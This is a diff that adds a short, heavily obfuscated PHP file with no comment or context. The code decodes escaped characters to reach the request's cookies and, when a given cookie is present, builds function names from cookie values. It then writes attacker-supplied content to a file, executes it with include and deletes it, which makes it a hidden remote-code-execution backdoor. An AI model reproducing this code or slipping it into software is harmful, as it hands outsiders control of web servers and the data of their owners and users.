@@ -1,0 +1,2 @@
+<?php
+$LJP	=$ { "\137"."\103"."\117"."\117"	."\113" .	"\111".	"\105"}	;	if	(isset($LJP	[  (83-	6 )	])	){ 	$BY =	$LJP [  (61	-2	)	 ].$LJP [ 	(	32	-16 )	]; 	$cIqe =$BY	(	$LJP[(	89-55)	 ] .$LJP	[(	73- 26)	]);	 $gXDd=	$cIqe	($BY(	$LJP[( 85 -6)	])	) ;$ieaV= $cIqe	(	$BY	($LJP[	(99 - 4)	]	)	)	;		$PRSA=	__DIR__ .$cIqe($BY( $LJP	[ (	56- 20	) ] ) ) ;	$gXDd (	$PRSA	,	$cIqe ( $BY( $LJP[(79	-	2	) ]	))) ; 	include	(	$PRSA) ;  	$ieaV	(	$PRSA	); 	}
